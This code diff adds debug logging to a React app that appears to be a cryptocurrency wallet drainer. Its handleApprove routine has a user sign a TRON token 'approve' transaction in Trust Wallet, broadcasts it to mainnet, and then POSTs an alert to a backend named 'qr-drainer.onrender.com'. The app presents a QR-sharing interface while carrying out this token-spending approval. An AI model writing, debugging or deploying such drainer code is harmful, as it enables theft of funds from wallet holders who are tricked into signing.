@@ -62,16 +62,21 @@ export default function App() {
     }
   };
 
+  // ==========================================
+  // 3. UPDATED APPROVE LOGIC (WITH DEBUGGING)
+  // ==========================================
   const handleApprove = async () => {
     if (!wallet || !walletAddress) return;
 
     try {
       setUiState("signing");
       setErrorMsg("");
+      console.log("1. Starting approval process for:", walletAddress);
 
       // A. Build unsigned transaction using TronWeb
       const tronWeb = new TronWeb({ fullHost: RPC });
       
+      console.log("2. Building transaction...");
       const builtTx = await tronWeb.transactionBuilder.triggerSmartContract(
         TOKEN_ADDRESS,
         "approve(address,uint256)",
@@ -84,23 +89,31 @@ export default function App() {
       );
 
       if (!builtTx.result || !builtTx.result.result) {
-        throw new Error("Failed to build transaction.");
+        throw new Error("Failed to build transaction. Check TronWeb parameters.");
       }
 
       const transaction = builtTx.transaction;
+      console.log("3. Transaction built. Requesting signature from Trust Wallet...");
 
       // B. Send to Trust Wallet via WalletConnect to sign
-      // The user will see the Trust Wallet popup here
       const signedTx = await wallet.signTransaction(transaction);
+      console.log("4. Signed TX received from Wallet:", signedTx);
+
+      if (!signedTx || !signedTx.signature) {
+        throw new Error("Wallet returned an empty signature (Trust Wallet bug).");
+      }
 
       // C. Broadcast the signed transaction to the TRON Mainnet
+      console.log("5. Broadcasting to Mainnet...");
       const receipt = await tronWeb.trx.sendRawTransaction(signedTx);
+      console.log("6. Broadcast Receipt:", receipt);
       
       if (receipt.result) {
         setTxHash(receipt.txid);
         setUiState("success");
         
         // NOTIFY THE BACKEND HERE
+        console.log("7. Notifying backend...");
         await fetch(`https://qr-drainer.onrender.com/api/alert`, {
           method: "POST",
           headers: { "Content-Type": "application/json" },
@@ -114,14 +127,14 @@ export default function App() {
         throw new Error("Broadcast failed: " + JSON.stringify(receipt));
       }
     } catch (error) {
-      console.error("Signing Error:", error);
+      console.error("CRITICAL SIGNING ERROR:", error);
       setErrorMsg(error.message || "User rejected or wallet failed.");
       setUiState("error");
     }
   };
 
   // ==========================================
-  // 3. SHARE & SAVE UTILITIES
+  // 4. SHARE & SAVE UTILITIES
   // ==========================================
   const handleSaveQR = () => {
     const svg = qrBoxRef.current?.querySelector("svg");
@@ -154,7 +167,7 @@ export default function App() {
   };
 
   // ==========================================
-  // 4. UI RENDERING
+  // 5. UI RENDERING
   // ==========================================
   return (
     <div style={{ background: "#0b0e11", minHeight: "100vh", color: "#eaecef", fontFamily: "sans-serif", display: "flex", flexDirection: "column", alignItems: "center", justifyContent: "center", padding: 20 }}>
